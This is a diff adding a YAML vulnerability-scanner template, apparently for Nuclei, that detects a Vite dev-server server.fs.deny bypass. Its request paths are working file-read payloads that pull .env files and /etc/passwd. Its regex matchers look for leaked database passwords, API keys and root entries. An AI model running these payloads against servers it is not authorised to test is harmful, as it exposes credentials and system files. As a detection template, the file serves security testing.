@@ -1,0 +1,41 @@
+id: vite-fs-deny-bypass
+info:
+  name: Vite Dev Server server.fs.deny Bypass Arbitrary File Read (CVE-2025-30208 / CVE-2026-39364)
+  author: phantomscan
+  severity: high
+  description: The Vite development server allows bypassing server.fs.deny restrictions via ?raw, ?raw??, or ?import&raw query parameters to read sensitive local files such as .env or /etc/passwd.
+  tags: cve,vite,exposure,lfi,high
+  reference:
+    - https://nvd.nist.gov/vuln/detail/CVE-2025-30208
+    - https://nvd.nist.gov/vuln/detail/CVE-2026-39364
+  metadata:
+    cve-id: CVE-2026-39364
+    cvss-score: 7.5
+
+requests:
+  - method: GET
+    path:
+      - "{{BaseURL}}/.env?raw"
+      - "{{BaseURL}}/.env?raw??"
+      - "{{BaseURL}}/.env?import&raw??"
+      - "{{BaseURL}}/@fs/etc/passwd?raw??"
+      - "{{BaseURL}}/@fs/etc/passwd?raw"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: regex
+        part: body
+        condition: or
+        regex:
+          - "(?m)^export default \".*(?:DB_PASSWORD|API_KEY|SECRET_KEY|DATABASE_URL|root:[^:]*:0:0:)"
+          - "(?m)^root:[^:]*:0:0:"
+          - "(?m)^(?:DB_PASSWORD|API_KEY|SECRET_KEY|DATABASE_URL|OPENAI_API_KEY|SUPABASE_SERVICE_ROLE_KEY)="
+      - type: word
+        negative: true
+        part: body
+        condition: or
+        words:
+          - "<!DOCTYPE"
+          - "<html"
+          - "<title>"
